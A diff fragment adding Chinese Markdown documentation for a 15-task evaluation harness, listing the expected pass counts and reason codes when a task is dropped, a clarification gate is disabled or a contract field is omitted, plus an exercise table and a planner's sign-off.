+`--drop-task T08` 只把 T08 标成 `not_run`，不从 `N_assigned` 去掉。`N_assigned` **15**，`N_run` **14**，`N_not_ready` **1**，`N_passed` **14**。基线通过率用 `N_run` 作分母，是 **14/14**。机制用 `N_assigned`，是 **14/15**。
+
+`--disable-gate clarification` 只让 T04 失败：它改成直接执行并取目录第一条 `gross_sales` 的 **26000**。`N_assigned` **15**，`N_run` **15**，`N_not_ready` **0**，`N_passed` **14**。T04 裁决从 PASS 变为 FAIL。
+
+`--drop-task` 传入 T01–T15 以外的编号时，原因码 `UNKNOWN_TASK`，计数保持 15、15、0、15。`--disable-gate` 传入 `clarification` 以外的值时，原因码 `UNKNOWN_GATE`，T04 仍 PASS。
+
+### 动手练习
+
+实验本体始终跑完预检、15 项、缺字段、删样本和关掉澄清这几段。下面三个参数只决定 `interactive_cli_run`。
+
+| 参数 | 默认 | 交互运行的期望 |
+| :--- | :--- | :--- |
+| `--omit-contract-field` | 空 | `metric_id` 时预检 `NOT_READY`，`N_run` **0**，`N_not_ready` **15** |
+| `--drop-task` | 空 | `T08` 时 `N_not_ready` **1**，基线 **14/14**，机制 **14/15** |
+| `--disable-gate` | 空 | `clarification` 时 T04 为 FAIL，观察到的金额 **26000**，`N_passed` **14** |
+
+### 规划方确认（2026-11-28）
+
+15 项全跑时四个计数是 **15、15、0、15**。删掉 T08 的样本后基线是 **14/14**，机制是 **14/15**。关掉澄清后门禁后 T04 失败，金额落到 **26000**。缺 `metric_id` 时套件不启动，`N_run` 是 **0**。金额用分，与 `benchmarks` 对照。不改 `DEMO-01`，不改 `fixtures/`，不调用大模型。七级漏斗不实现，只把差异写入 `ERRATA.md`。验收按 D-10，只跑 Windows 原生一轮。
